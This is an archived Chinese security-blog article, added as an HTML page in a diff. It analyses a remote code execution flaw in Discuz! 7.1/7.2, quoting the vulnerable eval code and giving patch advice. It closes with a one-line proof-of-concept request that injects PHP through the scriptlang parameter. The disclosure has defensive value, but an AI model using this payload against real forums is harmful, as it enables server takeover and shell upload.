@@ -1,0 +1,244 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Discuz! 7.1 &amp; 7.2 远程代码执行漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Discuz! 7.1 &amp; 7.2 远程代码执行漏洞</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2010-01-05 21:48:37
+
+<br>
+
+浏览：4325
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Discuz! 7.1 &amp; 7.2 远程代码执行漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2010-01-05 21:48:37</span>
+<span class="meta_comments"><a href="articles-1334.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">4325</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">首先说一下，漏洞是t00ls核心群传出去的，xhming先去读的，然后我后来读的，读出来的都是代码执行，1月5日夜里11点多钟，在核心群的黑客们的要求下，xhming给了个poc，我给了个exp，确实发现的是同一个问题。截止夜里2点多种我下线，还只有t00ls核心群里几个人知道我给出的exp，可我怎么也想不到，经过半天时间，exp就满天飞了，而且确实出自昨天我的那个版本。<br>
+<br>
+不难想象，exp流传的速度，A与B关系好，A发给B；B与C是好朋友，B发给C...总有人耐不住性子，泄露点风声，于是就人手一份。最受不了的是，竟然有些SB在群里拿来叫卖；实在不想说什么，要叫卖什么时候轮到你？人心不古，以后有的话还是自己藏着吧。<br>
+<br>
+上午漏洞告诉了Saiy，DZ官方的补丁很快就出来了吧。<br>
+<br>
+<strong>特别说明：产生漏洞的$scriptlang数组在安装插件后已经初始化，因此有安装插件的用户不受影响。</strong><br>
+<br>
+<strong>漏洞介绍：</strong><br>
+<br>
+Discuz！新版本7.1与7.2版本中的showmessage函数中eval中执行的参数未初始化，可以任意提交，从而可以执行任意PHP命令。<br>
+<br>
+<strong>漏洞分析：</strong><br>
+<br>
+下面来分析下这个远程代码执行漏洞，这个问题真的很严重，可以直接写shell的：<br>
+<br>
+<strong>一、漏洞来自showmessage函数：</strong><div id="code0"><pre><code class="php">function showmessage($message, $url_forward = '', $extra = '', $forwardtype = 0) {<br>
+extract($GLOBALS, EXTR_SKIP);//危险的用法，未初始化的变量可以直接带进函数，直接导致了问题产生，from [url]www.oldjun.com[/url]<br>
+global $hookscriptmessage, $extrahead, $discuz_uid, $discuz_action, $debuginfo, $seccode, $seccodestatus, $fid, $tid, $charset, $show_message, $inajax, $_DCACHE, $advlist;<br>
+define('CACHE_FORBIDDEN', TRUE);<br>
+$hookscriptmessage = $show_message = $message;$messagehandle = 0;<br>
+$msgforward = unserialize($_DCACHE['settings']['msgforward']);<br>
+$refreshtime = intval($msgforward['refreshtime']);<br>
+$refreshtime = empty($forwardtype) ? $refreshtime : ($refreshtime ? $refreshtime : 3);<br>
+$msgforward['refreshtime'] = $refreshtime * 1000;<br>
+$url_forward = empty($url_forward) ? '' : (empty($_DCOOKIE['sid']) &amp;&amp; $transsidstatus ? transsid($url_forward) : $url_forward);<br>
+$seccodecheck = $seccodestatus &amp; 2;<br>
+if($_DCACHE['settings']['funcsiteid'] &amp;&amp; $_DCACHE['settings']['funckey'] &amp;&amp; $funcstatinfo &amp;&amp; !IS_ROBOT) {<br>
+$statlogfile = DISCUZ_ROOT.'./forumdata/funcstat.log';<br>
+if($fp = @fopen($statlogfile, 'a')) {<br>
+@flock($fp, 2);<br>
+if(is_array($funcstatinfo)) {<br>
+$funcstatinfo = array_unique($funcstatinfo);<br>
+foreach($funcstatinfo as $funcinfo) {<br>
+fwrite($fp, funcstat_query($funcinfo, $message)."\n");<br>
+}<br>
+} else {<br>
+fwrite($fp, funcstat_query($funcstatinfo, $message)."\n");<br>
+}<br>
+fclose($fp);<br>
+$funcstatinfo = $GLOBALS['funcstatinfo'] = '';<br>
+}<br>
+}<br>
+<br>
+if(!defined('STAT_DISABLED') &amp;&amp; STAT_ID &gt; 0 &amp;&amp; !IS_ROBOT) {<br>
+write_statlog($message);<br>
+}<br>
+<br>
+if($url_forward &amp;&amp; (!empty($quickforward) || empty($inajax) &amp;&amp; $msgforward['quick'] &amp;&amp; $msgforward['messages'] &amp;&amp; @in_array($message, $msgforward['messages']))) {<br>
+updatesession();<br>
+dheader("location: ".str_replace('&amp;amp;', '&amp;', $url_forward));<br>
+}<br>
+if(!empty($infloat)) {<br>
+if($extra) {<br>
+$messagehandle = $extra;<br>
+}<br>
+$extra = '';<br>
+}<br>
+if(in_array($extra, array('HALTED', 'NOPERM'))) {<br>
+$discuz_action = 254;<br>
+} else {<br>
+$discuz_action = 255;<br>
+}<br>
+<br>
+include language('messages');<br>
+<br>
+$vars = explode(':', $message);//只要含:就可以了<br>
+if(count($vars) == 2 &amp;&amp; isset($scriptlang[$vars[0]][$vars[1]])) {//两个数字即可，用:分割<br>
+eval("\$show_message = \"".str_replace('"', '\"', $scriptlang[$vars[0]][$vars[1]])."\";");//$scriptlang未初始化，可以自定义，from [url]www.oldjun.com[/url]<br>
+} elseif(isset($language[$message])) {<br>
+$pre = $inajax ? 'ajax_' : '';<br>
+eval("\$show_message = \"".(isset($language[$pre.$message]) ? $language[$pre.$message] : $language[$message])."\";");<br>
+unset($pre);<br>
+}<br>
+<br>
+......<br>
+}</code></pre></div><strong>二、DZ的全局机制导致了未初始化的参数可以任意提交：</strong><div id="code1"><pre><code class="php">foreach(array('_COOKIE', '_POST', '_GET') as $_request) {<br>
+foreach($$_request as $_key =&gt; $_value) {<br>
+$_key{0} != '_' &amp;&amp; $$_key = daddslashes($_value);<br>
+}<br>
+}</code></pre></div><strong>三、misc.php正好有个可以自定义message的点，其实也是未初始化：</strong><div id="code2"><pre><code class="php">elseif($action == 'imme_binding' &amp;&amp; $discuz_uid) {<br>
+<br>
+if(isemail($id)) {<br>
+$msn = $db-&gt;result_first("SELECT msn FROM {$tablepre}memberfields WHERE uid='$discuz_uid'");<br>
+$msn = explode("\t", $msn);<br>
+$id = dhtmlspecialchars(substr($id, 0, strpos($id, '@')));<br>
+$msn = "$msn[0]\t$id";<br>
+$db-&gt;query("UPDATE {$tablepre}memberfields SET msn='$msn' WHERE uid='$discuz_uid'");<br>
+showmessage('msn_binding_succeed', 'memcp.php');<br>
+} else {<br>
+if($result == 'Declined') {<br>
+dheader("Location: memcp.php");<br>
+} else {<br>
+showmessage($response['result']);//$response没有初始化，可以自定义，from [url]www.oldjun.com[/url]<br>
+<br>
+}<br>
+}<br>
+<br>
+}</code></pre></div><strong>四、漏洞利用：</strong><br>
+<br>
+showmessage函数里$vars = explode(':', $message);然后message可以自己控制，于是就很容易了，参数是两个自定义的数组。<br>
+<br>
+<strong>五、漏洞修复：</strong><br>
+<br>
+1.有补丁的打补丁；<br>
+2.没有补丁可以暂时先注释引起漏洞的语句，或者对两个变量赋个值。<br>
+<br>
+<strong>poc：</strong><br>
+<br>
+（应Saiy的要求，不发exp了！）注册一个用户登陆,然后提交<br>
+misc.php?action=imme_binding&amp;response[result]=1:2&amp;scriptlang[1][2]={${phpinfo()}}</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
